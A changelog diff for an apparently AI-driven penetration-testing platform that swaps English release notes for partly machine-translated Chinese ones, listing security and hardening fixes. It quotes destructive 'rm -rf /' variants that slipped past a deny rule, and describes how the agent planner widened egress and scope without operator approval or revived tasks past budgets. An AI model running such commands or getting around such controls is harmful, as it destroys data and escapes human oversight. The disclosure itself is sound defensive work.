-- **`GET /api/traffic/exchange` reports which capture it returned**: the response carried only the raw `req`/`resp` text and stream counters, so a caller holding an exchange id could not tell which exchange the bodies came from or when it was captured. It now also returns `id` and `ts` (Unix seconds) from the exchange's metadata row. The bench-v2 R2 check needs that timestamp to credit a finding's `traffic_ref`, and without it every referenced capture was rejected as `traffic_ref_missing_timestamp`, leaving detection rate and precision at zero for any run with traffic verification on (the default; `--skip-traffic-verify` opts out).
-- **Ollama accepts the Main Agent's tools**: the `summary` pattern in the `record_fact` schema was unanchored, and Ollama refuses the whole request with HTTP 400 ("Pattern must start with '^' and end with '$'") when it turns a schema into a grammar, so the first turn failed. The pattern is now anchored and still means "contains a non-whitespace character", multi-line summaries included. A test fails on any unanchored pattern in the schema. Based on the approach in #599 by @Layfate (#595).
-- **`traffic_get` keeps compressed binary responses encoded** (follow-up to #606): the decoded view judged a body as binary only by a NUL byte in its first 512 bytes, so a gzip `application/pdf` without one was shown as text. It now uses the response `Content-Type` as well, the same check the body index applies. The response head is read before the body, so an exchange without a `Content-Encoding` no longer loads its spilled blobs, and the request blob is never loaded.
-- **`traffic_search` host matching**: a port search such as `host:8443` matched any capture of that host whose URL quoted `host:8443` in its query string (`?next=http://host:8443/`, typical of open-redirect and SSRF probes), because the authority prefix was not anchored to the scheme. It is now anchored to `http`, `https`, `ws` and `wss`. The recorded host keeps the client's case while the search is lowercased, so a capture of `https://Mixed.Example.com/` was not found by any host search; the comparison now ignores case. A compressed body with a bad checksum or trailing garbage now keeps the text decoded before the error instead of dropping out of the index, and the store directory guard on host delete ignores case for case-insensitive filesystems.
-- **Browser capture keeps a bounded request map**: unfinished debugger requests are capped at 500, and a request that fails to load is dropped instead of waiting for eviction. A stored body longer than 256K JavaScript characters is cut and marked `[truncated by extension]`. That count is UTF-16 code units, not bytes; the server still enforces its byte cap on ingest.
-- **The capture proxy no longer holds a response while indexing it** (#542): recording wrote the trigram full-text index of each body (up to 4 MiB) before the client got its response, so a 1 MB script added about 160 ms to its own response. The index text is now committed with the exchange into `ex_fts_pending` and indexed by a background worker; with the indexer idle, recording a 1 MiB script takes about 5 ms. Under a burst of large bodies a recording can still wait behind the entry being indexed, since both need the recorder's write lock. Body searches wait (up to 30 s) for entries queued before them, so they still find every exchange recorded before the search. Entries left by a crash or a stop are indexed on the next start, and shutdown no longer drains the queue. An entry whose exchange was deleted after it was queued is dropped.
-- **Host-filtered traffic searches no longer sort a host's whole history**: the capture index had `host` and `ts` indexed separately, so `traffic_search` and `Search` (`WHERE host=? ORDER BY ts DESC`) sorted every exchange of the host to return the newest few, and the host picker (`Hosts()`, polled every 5 s) scanned the table. A `(host, ts)` index replaces the `host` one. With 45k exchanges on one host, a host search drops from about 42 ms to 0.04 ms and the host list from 20 ms to 8 ms. The traffic page's own list (`Page()`) is unchanged. The index is built once, synchronously, on the first start after upgrading; on a store with millions of exchanges that delays startup and needs temporary disk space about the size of the index.
-- **The SOCKS5 listener refuses non-loopback clients for every auth method**: username/password was offered to any client and accepted any credentials, so a remote client got past the loopback-only rule for no-auth by offering method `0x02`. Credentials are still not verified (the username carries only the pace marker), so both methods are now accepted from loopback clients only; binding `ARTEX_SOCKS5_ADDR` to a non-loopback address no longer exposes an open proxy.
-- **Request bodies labelled multipart are capped**: the 32 MiB body cap skipped any request with a multipart `Content-Type`, so a JSON handler reading the body directly could be sent an unbounded body. Multipart bodies now get an upload-sized cap (the largest limit an upload handler sets).
-- **The `traffic_search` host example no longer names a real IP**: the tool description shown to the model used a routable third-party address; it now uses `192.0.2.10` (RFC 5737).
-- **Custom-tool placeholders are substituted once**: `renderTemplate` replaces each `{name}` in the original template only. A value that itself contains `{other}` stays text, including after shell quoting, and an unknown placeholder is left as written.
-- **Traffic host delete leaves the store directories in place**: a requested host whose sanitized name is `_index`, `_blobs`, `_ca`, `_delete_staging`, `.`, or `..` is not used as a directory. Those paths are the capture index, the blob store, the MITM CA, the delete staging area, or the traffic directory itself. Index rows for that host are still removed.
-- **Asset insert applies the JSON body cap**: `POST /api/assets` decodes through the shared JSON limit, including a `multipart/` request that the upload middleware leaves uncapped. A body over the cap is rejected before the database is touched.
-- **The LLM connection test honours the output-cap field name**: `POST /api/llm/test` never read a profile's `max_tokens_field`, so the Test button always sent the cap as `max_tokens`. An OpenAI reasoning model (o-series, GPT-5) rejects that with `unsupported_parameter` and a 400, so a profile set to `max_completion_tokens` failed the test even though conversations with it worked. The test now resolves the field from the form, falling back to the stored profile for the list-view test button, and normalises it the same way a profile save does (only the openai format with `max_completion_tokens` is kept).
-- **Skill endpoints no longer return database driver text**: a failure loading skill usage, missing-skill stats, or skill visibility is logged on the server and the client receives a fixed message.
-- **Hook `ReplaceAll` counts against the memory budget before it runs**: `strings.ReplaceAll`, `bytes.ReplaceAll` and `regexp.ReplaceAllString` built their result first and charged it after, so a hook that repeats a long string over many matches allocated far past the 4 MiB budget. With 1 MiB replaced into each byte of 1 MiB, the runtime asked for 1 TiB and the server process exited with `fatal error: runtime: out of memory`, in a dry run as on live traffic. The size of the result is now charged before it is built, and the hook stops with the memory limit.
-- **Agent list tools cap their page size**: `list_worker_traces`, `list_assets`, and `list_untested_assets` clamp a model-supplied limit or page size to 100, and clamp the page number and offset. A limit is no longer used raw as a slice capacity or a SQL page size.
-- **Legacy MCP SSE refuses an overlong line**: the endpoint announcement and the legacy event reader stop a line that grows past the existing JSON-RPC buffer cap, instead of buffering it with an unbounded read.
-- **The LLM connection test sends no tools**: the test passes an empty tool list, but the agent SDK still added its background-task tools (`TaskOutput`, `TaskStop`, `TaskList`, `Monitor`), so some models answered with a call to one of them or with tool-like text instead of `OK`, and a local reasoning model could spend the whole 30-second budget deciding whether to use them. The test now turns those tools off, the same way goal decomposition does (#526).
-- **Missing Docker buildx is reported before the build**: without the buildx plugin, Compose only warns and falls back to the legacy builder, which fails on the Dockerfile's first `FROM --platform=$BUILDPLATFORM` with `failed to parse platform`. `install.sh` (all-Docker) and `update.sh` (Docker update) now check `docker buildx version` first and stop with an install hint, and the automatic Docker install on apt-based distros not covered by get.docker.com installs the buildx package as well. The README Docker section names buildx as a requirement.
-- **A goal URL followed by punctuation is still seeded**: a goal such as `Assess http://juiceshop:3000.` no longer logs `could not parse a target host/IP` and skips the site. Trailing punctuation, including full-width `。` and a closing bracket that has no matching opener, is trimmed from the URL before it is parsed, so `http://[::1]` is left alone. The scheme the goal names is kept and a final period does not end up in the host.
-- **Task timeout triggers fire for every task**: `on_task_timeout` used the task id as a watermark, but tasks time out in deadline order. Once a newer task timed out first, an older task that timed out later was never fired for. Fired timeouts are now kept in a persisted set, like met goals; on first start the set is seeded with the tasks already timed out, so nothing replays.
-- **A named pipe in the task workspace no longer hangs the archive worker**: packing opened every non-directory entry, and opening a FIFO blocks until a writer appears, so the single archive worker stopped there and every later archive, restore and delete job waited behind it. A socket failed the archive instead, and a device was packed but refused on restore. The packer now skips every entry that is neither a directory nor a regular file, as it already did for symlinks.
-- **Task form does not keep test-account secrets on screen**: after a task is created the credential rows are cleared, and the password field is masked.
-- **LLM connection-test logs stay one line**: the response body written by a connection test has CR and LF replaced with spaces before it is logged, so the body cannot start a second log record.
-- **Benchmark judge validation**: grading and the judge's falsification battery require one verdict per ground-truth ID, actual boolean decisions and gates, and matches to the supplied scanner findings. Invalid grading responses use the existing three-attempt budget and abort without writing scores, rather than counting duplicate IDs or truthy strings such as `"false"`.
-- **Live log subscribers can no longer crash the process**: a client disconnect closes its log channel. The sink now delivers a line while it still holds the subscriber lock, so that close cannot land in the middle of the send.
-- **Notification delivery ignores HTTP_PROXY**: the dial guard checks the address it connects to. An environment proxy made that address the proxy, so a link-local target could still be reached. Notification HTTP now connects directly.
-- **Captured traffic blobs are owner-only**: HTTP and raw-stream bodies spilled out of the database are written `0600`, and their bucket directory is `0700`. An existing blob is tightened when it is seen again.
-- **Asset URLs drop userinfo when parsing fails**: a URL `url.Parse` rejects is no longer stored unchanged. The `scheme://userinfo@` prefix is removed first, so a password in that prefix does not land in the asset row.
-- **Hook `==` keeps the fraction of a float**: comparing a float with an integer truncated the float first, so `1.5 == 1` and `-0.5 == 0` were true. A number decoded by `json.Decode` is a float, so a hook testing `m["amount"] == 0` matched `{"amount":0.5}`. A float on either side is now compared as a float.
-- **Hook `range` counts against the memory budget**: ranging over a body, slice, string, or map charges the iteration before the loop. A body larger than the hook budget now stops with the memory limit instead of allocating one element at a time with no check.
-- **Chat upload name search stops**: choosing `name`, `name-1`, `name-2`, … now returns an error when the filesystem rejects the path or after 10000 collisions, instead of looping while `Stat` keeps failing.
-- **Uploads do not follow a symlink**: chat and workspace uploads `Lstat` the destination and refuse to write when it is already a symlink. A dangling link is no longer treated as a free name.
-- **Hardening follow-up for the upload and capture fixes**: existing spill blob directories and files are tightened on startup, hook `range` charges 32 bytes per pair, and uploads open with `O_NOFOLLOW` on Unix. The Windows upload path keeps the `Lstat` check.
-- **Docker Compose database passwords with URL-special characters**: `docker-compose.yml` no longer pastes `POSTGRES_PASSWORD` into `ARTEX_PG_DSN`. The server builds the URL from `ARTEX_PG_HOST`, `ARTEX_PG_PORT`, `ARTEX_PG_USER`, `ARTEX_PG_PASSWORD`, `ARTEX_PG_DBNAME` and `ARTEX_PG_SSLMODE`, percent-encoding the user and password, so `/`, `?`, `%`, `@`, `:` and spaces connect. An explicit `ARTEX_PG_DSN` still wins and is not rewritten. `ARTEX_PG_PASSWORD` is removed from the environment with the other startup secrets (#450).
-- **A CORS proof must use a browser-serialized origin and a matching response**: a finding could reach `verified` when the bound exchange carried an `Origin` header no browser sends, or a response that never authorized that origin, because verification only checked that the quoted body was present. CORS-class findings now parse the bound request and response heads, require an RFC 6454 serialized origin, and require `Access-Control-Allow-Origin` to be that exact origin or `*` without credentials; otherwise the finding stays `unverified` with the reason in the verification note. The check reads the finding's own class, so other verification paths are unchanged (#720).
-- **Egress stops retrying JavaScript bot-mitigation checkpoints**: a `403`, `429` or `503` serving a Vercel, Cloudflare or AWS WAF challenge was treated as a rate limit and retried with backoff, spending the request budget and model tokens on responses a raw HTTP retry cannot get past. An explicit mitigation header, or a Vercel challenge marker in the first 8 KiB of the body, now closes the response and returns a `BotCheckpoint` error that points the agent at browser tooling. Ordinary `429`/`503` rate limits and plain `403` responses keep their retry behavior (#721).
-- **Run budgets now bound planner rounds and revive loops** (#705): a task could exhaust its run budget while planner rounds kept starting, and an agent-driven `set_goals` could revive a timed-out task indefinitely, which is how the report reached 18.4M tokens against a 250k cap. A normal planner round now starts only when the remaining budget covers the planner estimate plus the next worker, each round has its own turn allowance and usage meter, and once lifetime spend passes the task budget plus the wrap-up reserve the settle sequence skips the final planner round instead of spending more. Automatic agent revival refuses timed-out, settling and budget-exhausted tasks; an operator resume from the console or the chat still works while no run budget is exhausted. A task without a configured budget behaves exactly as before (#705, #714).
-- **Chat uploads are anchored in the data directory** (GHSA-r7q2, GHSA-7h5v): `POST /api/chat/upload` created `uploads/` and wrote through the joined path, so an exec process that owns the task workspace could replace the directory with a symlink and make the panel write operator uploads outside it. Every upload is created and written through `os.OpenRoot` on the data directory, each path component is verified with `Lstat`, and the file is opened with `O_CREATE|O_EXCL`, so a symlinked `uploads/` is refused and an existing file is never followed or overwritten.
-- **Task archive journals are validated before any move** (GHSA-fqvh): the staging and restore journals were trusted, so a planted `journal.json` could make the panel `MkdirAll` and `Rename` arbitrary paths as root. Archive id, task id, every `Relative` under `payload/files`, and every `Source`/`Destination` against the server-derived task, spill and transcript paths are checked before a move, and `archives` is no longer reachable through the workspace API.
-- **Workspace writes are race-free** (GHSA-3p3q): `wsWrite`, `wsMkdir` and `wsUpload` resolved the path and then wrote to it, so replacing a parent with a symlink between the check and the write escaped the workspace. They now create, write and rename through `os.OpenRoot` on the data directory, with each component verified as a real directory.
-- **Sandbox cleanup proves removal before reporting success** (GHSA-cqpr): `Kill` and `Delete` ignored Docker transport and status failures, so a worker or egress proxy could survive Pause/Delete while the control plane cleared its identifiers and returned success. Container and network removal now return errors (404 counts as proven absent), `Kill` clears the worker ID only after the container is stopped or absent, `Delete` kills from the captured state and unpublishes the task only after every resource is proven gone, cleanup uses a fresh bounded context instead of the cancelled request, and a per-task mutex serializes concurrent cleanup. A failed cleanup returns a retryable error.
-- **Company egress is frozen at operator approval** (GHSA-4m9x): an approved `kind='company'` task scope expanded at run time from live `company_scope` and attributed assets, and the planner's `add_company_scope` writes both, so one approval followed by a scope write widened sandbox egress without a new decision. Migration `0024_task_scope_egress.sql` adds `task_scope_egress`; the domains and CIDRs are materialized when the operator approves the company and `taskSandboxRunInfo` reads only that snapshot. Existing grants are backfilled with their current inventory, and re-approving the company refreshes the snapshot.
-- **DNS enrichment uses the deployment resolver** (GHSA-g68q): enrichment queried `dnsx.DefaultResolvers` (Cloudflare, Google, Quad9, OpenDNS) regardless of the configured proxy, sending target hostnames and timing outside the approved egress path. `ARTEX_DNS_RESOLVERS` selects the resolvers: unset uses `/etc/resolv.conf`, `off` disables enrichment, a list restricts it, and no usable resolver keeps enrichment disabled instead of falling back to a public one.
-- **Model clients refuse cross-origin redirects** (GHSA-77xh, GHSA-h7g8): a model client built without an explicit redirect policy followed any 30x and replayed the body and credential headers at the new host. Same-origin redirects remain; every other hop is returned as the final response. The GHCR compose file also defaults to the released 0.7.1 images instead of `latest`, the Playwright skill installs the pinned `@playwright/cli@0.1.22`, and the API-recon skill uses `npm ci --ignore-scripts` against its lockfile. Digest pinning of base images and Norma's framework-internal hardening remain tracked in the fork.
-- **The LLM connection test goes through the model URL guard** (GHSA-39w9): `POST /api/llm/test` accepted any `base_url` and proxy, made the request, and returned the reply or the provider error text, while `/api/llm/models` was already guarded. Both URLs are validated now, every connection and redirect is re-checked at dial time, and the `*_PROXY` environment is ignored. Only public addresses are accepted; a local model server is tested by adding its exact `host:port` to `ARTEX_LLM_PRIVATE_ENDPOINTS`, and SOCKS5 proxies are refused because the guard cannot see the destination behind them.
-- **Target fingerprint dials through the pinned target gate** (GHSA-589f): the fingerprint client used `http.DefaultTransport`, so the environment proxy and a fresh DNS answer could reach a private or metadata address after the pre-check. It now uses its own transport, never the `*_PROXY` environment, and dials through the gate's pinned dialer.
-- **0.0.0.0/8 is not a public address** (GHSA-663x): `ValidateExemptionHost` and `IsNonPublicAddr` accepted `0.0.0.0/8`, so `0.0.0.1` could be exempted from the target gate or used as a model endpoint. The range is rejected.
-- **The recording proxy keeps hosts on separate upstream connections** (GHSA-q37j): with capture enabled, a plain-HTTP request for a second host reused the first host's upstream connection, Cookie and Authorization headers included. A request for another host now takes a separate client and dials its own host.
-- **`update_finding_report` is scoped to the caller's task** (GHSA-ph8r): the tool wrote and verified by node id with no ownership check, so any agent holding it could overwrite another engagement's report. It now refuses a finding that belongs to another task, keeps inherited findings read-only, and fails closed without a task context.
-- **Intercept rules reach deferred and MCP tools** (GHSA-f7fv): the hook only saw `ExecuteExtraTool`, so a deny or ask rule keyed on the real custom or MCP tool never matched. The wrapper input is unwrapped and the rules and the persistence approval are evaluated on the inner call, keeping the stricter of the two decisions.
-- **The custom-tool test endpoint applies the rules and writes the audit** (GHSA-m27c): it dispatched the rendered command, script or URL without evaluating the intercept rules or recording the decision. It now runs the built-in and operator rules on the text it is about to run, refuses a deny or an unanswered ask, and logs the decision.
-- **Custom script tools pass the target gate** (GHSA-8g8c, script half): `runScriptTool` only ran the stateful check, so a gated task could run a script that reaches any destination. The script text goes through the same destination gate as a command before the interpreter starts.
-- **`config.json` stays at 0600** (GHSA-8g8c, install half): the installer wrote the file with the ambient umask and a non-root start returned before the permission tightening. The installer chmods it and the start path tightens it before anything else.
-- **The `rm -rf` rule matches separated flags** (GHSA-2crf): the built-in rules required `rf` in one token, so `rm -r -f /`, `rm -R -f /` and `rm -f -r /` passed. Both seeded patterns accept combined and separate flags, and a new seed version rewrites the old pattern on existing installs without touching operator-edited rules.
-- **Task scope reads require operator approval** (GHSA-53wc): the asset, company and lesson read paths still honoured agent-written `task_scope` rows, so the planner could widen what it reads. Those reads now require `approved_by_operator`, like the sandbox egress; the coverage ledger still counts every row.
-- **Asset block rules match canonical addresses** (GHSA-3vq4, GHSA-v6j2): `exact_ip`, `exact_domain` and `fuzzy_ip` compared raw strings, so an expanded IPv6, a trailing dot or an uppercase domain silently failed open. Both sides are canonicalized for matching and at save.
+- **`GET /api/traffic/exchange` 报告捕获它返回**：响应仅携带原始 `req`/`resp` 文本和流计数器，因此持有交换 ID 的调用者无法判断主体来自哪个交换或何时被捕获。现在，它还从交换的元数据行返回 `id` 和 `ts`（Unix 秒）。 bench-v2 R2 检查需要该时间戳来记入结果的 `traffic_ref`，如果没有它，每个引用的捕获都会被拒绝为 `traffic_ref_missing_timestamp`，从而使任何启用流量验证的运行的检测率和精度为零（默认；`--skip-traffic-verify` 选择退出）。
+- **Ollama 接受主代理的工具**：`record_fact` 模式中的 `summary` 模式未锚定，Ollama 在将模式转换为语法时以 HTTP 400（“模式必须以 '^' 开头并以 '$' 结尾”）拒绝整个请求，因此第一次转向失败。该模式现在已锚定，仍然意味着“包含非空白字符”，包括多行摘要。对模式中任何未锚定模式的测试都会失败。基于 @Layfate (#595) 的 #599 中的方法。
+- **`traffic_get` 保持压缩的二进制响应编码**（#606 的后续）：解码视图仅通过前 512 字节中的 NUL 字节来判断主体是否为二进制，因此没有的 gzip `application/pdf` 显示为文本。现在它也使用响应 `Content-Type`，同样检查主体索引也适用。响应头在正文之前读取，因此没有 `Content-Encoding` 的交换不再加载其溢出的 blob，并且请求 blob 永远不会加载。
+- **`traffic_search` 主机匹配**：诸如 `host:8443` 之类的端口搜索与该主机的任何捕获相匹配，该主机的 URL 在其查询字符串中引用了 `host:8443`（`?next=http://host:8443/`，典型的开放重定向和 SSRF 探针），因为权限前缀未锚定到该方案。它现在锚定到 `http`、`https`、`ws` 和 `wss`。记录的主机在搜索时保留客户端的大小写，因此任何主机搜索都找不到 `https://Mixed.Example.com/` 的捕获；现在比较忽略大小写。具有错误校验和或尾随垃圾的压缩体现在会在错误发生之前保留文本解码，而不是从索引中删除，并且主机删除上的存储目录保护会忽略不区分大小写的文件系统的大小写。
+- **浏览器捕获保留有界请求映射**：未完成的调试器请求上限为 500，并且加载失败的请求将被丢弃，而不是等待驱逐。长度超过 256K JavaScript 字符的存储主体将被剪切并标记为 `[truncated by extension]`。该计数是 UTF-16 代码单元，而不是字节；服务器仍然在摄取时强制执行其字节上限。
+- **捕获代理在索引时不再保留响应** (#542)：在客户端收到响应之前记录写入每个正文的三元组全文索引（最多 4 MiB），因此 1 MB 脚本为其自己的响应添加了大约 160 毫秒。索引文本现在通过交换提交到 `ex_fts_pending` 并由后台工作人员索引；在索引器空闲的情况下，录制 1 MiB 脚本大约需要 5 毫秒。在突发的大主体下，记录仍然可以在被索引的条目之后等待，因为两者都需要记录器的写锁。正文搜索会等待（最多 30 秒）在它们之前排队的条目，因此它们仍然会找到搜索之前记录的每个交换。崩溃或停止留下的条目将在下次启动时编制索引，并且关闭不再耗尽队列。其交换在排队后被删除的条目将被丢弃。
+- **主机过滤的流量搜索不再对主机的整个历史记录进行排序**：捕获索引将 `host` 和 `ts` 分开索引，因此 `traffic_search` 和 `Search` (`WHERE host=? ORDER BY ts DESC`) 对主机的每个交换进行排序以返回最新的几个，并且主机选择器（`Hosts()`，每 5 秒轮询一次）扫描表。 `(host, ts)` 索引取代了 `host` 索引。通过一台主机上的 45k 交换，主机搜索时间从大约 42 毫秒下降到 0.04 毫秒，主机列表从 20 毫秒下降到 8 毫秒。流量页面自己的列表（`Page()`）不变。升级后首次启动时同步构建一次索引；在具有数百万个交换的存储上，会延迟启动并且需要大约索引大小的临时磁盘空间。
+- **SOCKS5 侦听器拒绝每种身份验证方法的非环回客户端**：username/password 被提供给任何客户端并接受任何凭据，因此远程客户端通过提供方法 `0x02` 绕过了无身份验证的仅环回规则。凭证仍未验证（用户名仅携带速度标记），因此这两种方法现在仅从环回客户端接受；将 `ARTEX_SOCKS5_ADDR` 绑定到非环回地址不再公开开放代理。
+- **标记为多部分的请求主体有上限**：32 MiB 主体上限跳过了任何带有多部分 `Content-Type` 的请求，因此直接读取主体的 JSON 处理程序可以发送无界主体。多部分主体现在获得上传大小上限（上传处理程序设置的最大限制）。
+- **`traffic_search` 主机示例不再命名真实 IP**：向模型显示的工具描述使用了可路由的第三方地址；它现在使用 `192.0.2.10` (RFC 5737)。
+- **自定义工具占位符被替换一次**：`renderTemplate` 仅替换原始模板中的每个 `{name}`。本身包含 `{other}` 的值保留文本，包括 shell 引用之后，并且未知占位符保留为书面形式。
+- **流量主机删除将存储目录保留在原位**：已清理名称为 `_index`、`_blobs`、`_ca`、`_delete_staging`、`.` 或 `..` 的请求主机不用作目录。这些路径是捕获索引、blob 存储、MITM CA、删除暂存区域或流量目录本身。该主机的索引行仍会被删除。
+- **资产插入应用 JSON 主体上限**：`POST /api/assets` 通过共享 JSON 限制进行解码，包括上传中间件未限制的 `multipart/` 请求。在接触数据库之前，盖上的主体会被拒绝。
+- **LLM 连接测试遵循输出上限字段名称**：`POST /api/llm/test` 从未读取配置文件的 `max_tokens_field`，因此“测试”按钮始终将上限发送为 `max_tokens`。 OpenAI 推理模型（o 系列，GPT-5）拒绝使用 `unsupported_parameter` 和 400，因此设置为 `max_completion_tokens` 的配置文件未能通过测试，尽管与其进行对话。现在，测试解析表单中的字段，回退到列表视图测试按钮的存储配置文件，并以与配置文件保存相同的方式对其进行规范化（仅保留带有 `max_completion_tokens` 的 openai 格式）。
+- **技能端点不再返回数据库驱动程序文本**：加载技能使用失败、缺少技能统计信息或技能可见性会记录在服务器上，并且客户端会收到固定消息。
+- **钩子 `ReplaceAll` 在运行之前计入内存预算**：`strings.ReplaceAll`、`bytes.ReplaceAll` 和 `regexp.ReplaceAllString` 首先构建其结果，然后对其进行计费，因此在许多匹配项上重复长字符串的钩子分配的分配远远超出了 4 MiB 预算。将 1 MiB 替换为 1 MiB 的每个字节后，运行时要求 1 TiB，并且服务器进程以 `fatal error: runtime: out of memory` 退出，就像实时流量一样进行空运行。现在，结果的大小在构建之前被收取，并且钩子因内存限制而停止。
+- **代理列表工具限制其页面大小**：`list_worker_traces`、`list_assets` 和 `list_untested_assets` 将模型提供的限制或页面大小限制为 100，并限制页码和偏移量。限制不再原始用作切片容量或 SQL 页面大小。
+- **旧版 MCP SSE 拒绝过长的行**：端点公告和旧版事件读取器停止超出现有 JSON-RPC 缓冲区上限的行，而不是使用无界读取对其进行缓冲。
+- **LLM 连接测试不发送任何工具**：测试通过了一个空的工具列表，但代理 SDK 仍然添加了其后台任务工具（`TaskOutput`、`TaskStop`、`TaskList`、`Monitor`），因此某些模型通过调用其中之一或使用类似工具的文本而不是 `OK` 进行应答，并且本地推理模型可能会花费整个 30 秒预算决定是否使用它们。现在测试会关闭这些工具，就像目标分解一样 (#526)。
+- **在构建之前报告缺少 Docker buildx**：如果没有 buildx 插件，Compose 只会发出警告并回退到旧版构建器，这会在 Dockerfile 的第一个 `FROM --platform=$BUILDPLATFORM` 和 `failed to parse platform` 上失败。 `install.sh`（全 Docker）和 `update.sh`（Docker 更新）现在首先检查 `docker buildx version` 并停止并显示安装提示，并且 get.docker.com 未涵盖的基于 apt 的发行版上的自动 Docker 安装也会安装 buildx 软件包。 README Docker 部分将 buildx 命名为要求。
+- **后跟标点符号的目标 URL 仍然是种子**：诸如 `Assess http://juiceshop:3000.` 之类的目标不再记录 `could not parse a target host/IP` 并跳过该站点。尾随标点符号（包括全角 `。` 和没有匹配开启符的右括号）会在解析之前从 URL 中删除，因此 `http://[::1]` 会被保留。保留目标名称的方案，并且最后一节不会在主机中结束。
+- **任务超时触发每个任务的触发**：`on_task_timeout` 使用任务 ID 作为水印，但任务按截止时间顺序超时。一旦较新的任务首先超时，随后超时的较旧的任务就永远不会被解雇。触发的暂停现在保存在一个持久的集合中，就像达到的目标一样；第一次启动时，该集合会播种已超时的任务，因此不会重播任何内容。
+- **任务工作区中的命名管道不再挂起存档工作程序**：打包打开每个非目录条目，并打开 FIFO 块，直到写入程序出现，因此单个存档工作程序停在那里，并且每个后续存档、恢复和删除作业都在其后面等待。相反，套接字使存档失败，并且设备已打包但在恢复时被拒绝。打包程序现在会跳过每个既不是目录也不是常规文件的条目，就像它对符号链接所做的那样。
+- **任务表单不会在屏幕上保留测试帐户的秘密**：创建任务后，凭证行将被清除，密码字段将被屏蔽。
+- **LLM 连接测试日志保留一行**：连接测试写入的响应正文在记录之前已将 CR 和 LF 替换为空格，因此正文无法启动第二条日志记录。
+- **基准法官验证**：评分和法官的伪造电池需要每个真实 ID、实际布尔决策和门以及与提供的扫描仪结果的匹配做出一个判决。无效的评分响应使用现有的三次尝试预算并在不写入分数的情况下中止，而不是计算重复的 ID 或真实字符串（例如 `"false"`）。
+- **实时日志订阅者不能再使进程崩溃**：客户端断开连接会关闭其日志通道。现在，接收器在仍持有订阅者锁的同时传送一条线路，因此 close 无法在发送过程中发生。
+- **通知传送忽略 HTTP_PROXY**：拨号防护检查它连接到的地址。环境代理使该地址指向代理，因此仍然可以到达链接本地目标。通知 HTTP 现在直接连接。
+- **捕获的流量 blob 仅供所有者使用**：HTTP 和从数据库溢出的原始流主体写入 `0600`，其存储桶目录为 `0700`。当再次看到现有的斑点时，它会被收紧。
+- **解析失败时资产 URL 会删除用户信息**： URL `url.Parse` 拒绝的内容不再按原样存储。 `scheme://userinfo@` 前缀首先被删除，因此该前缀中的密码不会出现在资产行中。
+- **钩子 `==` 保留浮点数的小数**：将浮点数与整数进行比较首先截断浮点数，因此 `1.5 == 1` 和 `-0.5 == 0` 为 true。 `json.Decode` 解码的数字是浮点数，因此测试 `m["amount"] == 0` 的钩子与 `{"amount":0.5}` 匹配。现在将两侧的浮动体作为浮动体进行比较。
+- **钩子 `range` 计入内存预算**：范围在主体、切片、字符串或映射上，对循环之前的迭代进行收费。现在，大于钩子预算的主体会因内存限制而停止，而不是一次分配一个元素而不进行检查。
+- **聊天上传名称搜索停止**：选择 `name`、`name-1`、`name-2`... 现在，当文件系统拒绝路径或在 10000 次冲突后返回错误，而不是在 `Stat` 不断失败时循环。
+- **上传不遵循符号链接**：聊天和工作区上传 `Lstat` 目标，并在它已经是符号链接时拒绝写入。悬空链接不再被视为免费名称。
+- **强化上传和捕获修复的后续操作**：现有的溢出 blob 目录和文件在启动时会被收紧，挂钩 `range` 每对收费 32 字节，并在 Unix 上使用 `O_NOFOLLOW` 打开上传。 Windows上传路径保留`Lstat`检查。
+- **Docker 使用 URL 特殊字符编写数据库密码**：`docker-compose.yml` 不再将 `POSTGRES_PASSWORD` 粘贴到 `ARTEX_PG_DSN` 中。服务器根据 `ARTEX_PG_HOST`、`ARTEX_PG_PORT`、`ARTEX_PG_USER`、`ARTEX_PG_PASSWORD`、`ARTEX_PG_DBNAME` 和 `ARTEX_PG_SSLMODE` 构建 URL，对用户和密码进行百分比编码，因此 `/`、`?`、`%`、`@`、`:` 和空格连接。显式的 `ARTEX_PG_DSN` 仍然获胜并且不会被重写。 `ARTEX_PG_PASSWORD` 与其他启动密钥 (#450) 一起从环境中删除。
+- **CORS 证明必须使用浏览器序列化的源和匹配的响应**：当绑定交换携带浏览器未发送的 `Origin` 标头或从未授权该源的响应时，结果可能会到达 `verified`，因为验证仅检查引用的正文是否存在。 CORS 类结果现在解析绑定的请求和响应头，需要 RFC 6454 序列化源，并要求 `Access-Control-Allow-Origin` 是确切的源或没有凭据的 `*`；否则，结果仍为 `unverified`，并在验证说明中注明原因。该检查读取结果自己的类，因此其他验证路径保持不变（#720）。
+- **出口停止重试 JavaScript 机器人缓解检查点**：为 Vercel、Cloudflare 或 AWS WAF 质询提供服务的 `403`、`429` 或 `503` 被视为速率限制并通过退避重试，将请求预算和模型令牌花费在原始 HTTP 重试无法通过的响应上。现在，显式缓解标头或正文前 8 KiB 中的 Vercel 质询标记会关闭响应并返回 `BotCheckpoint` 错误，将代理指向浏览器工具。普通 `429`/`503` 速率限制和普通 `403` 响应保留其重试行为 (#721)。
+- **运行预算现在绑定规划器轮次和恢复循环** (#705)：当规划器轮次继续启动时，任务可能会耗尽其运行预算，并且代理驱动的 `set_goals` 可以无限期地恢复超时任务，这就是报告如何在 25 万个上限的情况下达到 1840 万个代币的原因。现在，仅当剩余预算覆盖规划器估计加上下一个工作人员时，正常的规划器回合才会开始，每轮都有自己的轮次津贴和使用量表，一旦生命周期支出超过任务预算加上总结储备，结算序列就会跳过最后的规划器回合，而不是花费更多。自动代理复活拒绝超时、结算和预算耗尽的任务；操作员从控制台恢复或聊天仍然有效，同时没有运行预算耗尽。没有配置预算的任务的行为与以前完全相同（#705、#714）。
+- **聊天上传锚定在数据目录中**（GHSA-r7q2、GHSA-7h5v）：`POST /api/chat/upload` 创建了 `uploads/` 并通过连接路径写入，因此拥有任务工作区的 exec 进程可以用符号链接替换该目录，并使面板在其外部写入操作员上传。每次上传都是通过 `os.OpenRoot` 在数据目录上创建和写入的，每个路径组件都使用 `Lstat` 进行验证，并且文件使用 `O_CREATE|O_EXCL` 打开，因此符号链接的 `uploads/` 会被拒绝，并且现有文件永远不会被跟踪或覆盖。
+- **任务存档日志在任何移动之前都会经过验证** (GHSA-fqvh)：暂存和恢复日志是可信的，因此植入的 `journal.json` 可以使面板 `MkdirAll` 和 `Rename` 任意路径作为根。存档 ID、任务 ID、`payload/files` 下的每个 `Relative` 以及针对服务器派生任务的每个 `Source`/`Destination`、溢出和转录路径在移动之前都会进行检查，并且不再可以通过工作区 API 访问 `archives`。
